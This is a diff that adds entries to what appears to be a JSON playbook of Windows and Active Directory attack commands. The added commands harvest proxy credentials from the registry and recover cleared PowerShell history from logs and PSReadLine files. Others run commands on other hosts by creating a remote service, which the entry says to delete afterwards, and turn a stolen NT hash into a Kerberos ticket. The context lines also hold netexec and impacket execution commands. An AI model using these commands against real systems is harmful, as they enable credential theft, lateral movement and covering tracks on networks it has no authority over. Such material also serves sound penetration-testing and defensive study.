@@ -16105,6 +16105,22 @@
   ],
   "alternatives": [
    {
+    "cmd": "reg query \"HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Internet Settings\" /s",
+    "explanation": "Proxy configuration, which on a corporate build sometimes carries the credential the proxy wants"
+   },
+   {
+    "cmd": "powershell -c \"Get-WinEvent Microsoft-Windows-PowerShell/Operational | ? Id -eq 4104 | % {$_.Message}\"",
+    "explanation": "Script Block Logging keeps the whole command, decoded, even when the history file was cleared - event 4104 is the one to read"
+   },
+   {
+    "cmd": "powershell -c \"Get-History; type (Get-PSReadlineOption).HistorySavePath\"",
+    "explanation": "Get-History is this session only; the PSReadLine file survives Clear-History and reboots. Read both"
+   },
+   {
+    "cmd": "type %APPDATA%\\Microsoft\\Windows\\PowerShell\\PSReadLine\\ConsoleHost_history.txt",
+    "explanation": "The path spelled out for a cmd shell, where the PowerShell one-liner is not available"
+   },
+   {
     "cmd": "Get-ChildItem C:\\Users\\<USER>\\AppData\\Local -Include *.db,*.sqlite,*.json,*.config -File -Recurse -ErrorAction SilentlyContinue",
     "explanation": "Application local storage. Note-taking apps, mail and chat clients keep session files and SQLite databases with credentials in them"
    },
@@ -21172,6 +21188,10 @@
   ],
   "alternatives": [
    {
+    "cmd": "sc \\\\\\\\<HOST> create svc binpath= \"cmd /c <CMD>\" start= auto && sc \\\\\\\\<HOST> start svc",
+    "explanation": "Remote service creation with nothing uploaded - the fallback when WinRM, WMI and DCOM are all refused. Note the space after each equals sign, and delete the service afterwards"
+   },
+   {
     "cmd": "nxc smb $IP -u administrator -p '<PASS>' --local-auth --exec-method smbexec -X 'whoami'",
     "explanation": "Command execution as SYSTEM with a local admin credential. -X runs PowerShell; --exec-method picks the transport when the default is blocked"
    },
@@ -22730,6 +22750,10 @@
   ],
   "alternatives": [
    {
+    "cmd": "net use \\\\<DC_HOST>\\sysvol",
+    "explanation": "The middle step people skip: a network action inside the pth process is what turns the hash into a Kerberos ticket. klist afterwards to confirm one exists"
+   },
+   {
     "cmd": "impacket-wmiexec -k -no-pass domain.local/user@target.domain.local",
     "explanation": "WMI instead of psexec, over the same ticket. Leaves no service behind on the target and often succeeds where psexec is blocked",
     "note": "Gives a semi-interactive shell rather than a full one."
@@ -22737,7 +22761,8 @@
   ],
   "conditional": {
    "when": "you hold an NT hash (or AES key) and NTLM authentication is blocked, or the next step needs a Kerberos ticket — delegation, S4U or a Kerberos-only service. If plain pass-the-hash already works, you do not need this"
-  }
+  },
+  "install": "Rubeus asktgt /rc4 /ptt does the same in one step but Rubeus is not on this box - bring it yourself or use the mimikatz sequence."
  },
  {
   "id": "v3-adx-1",
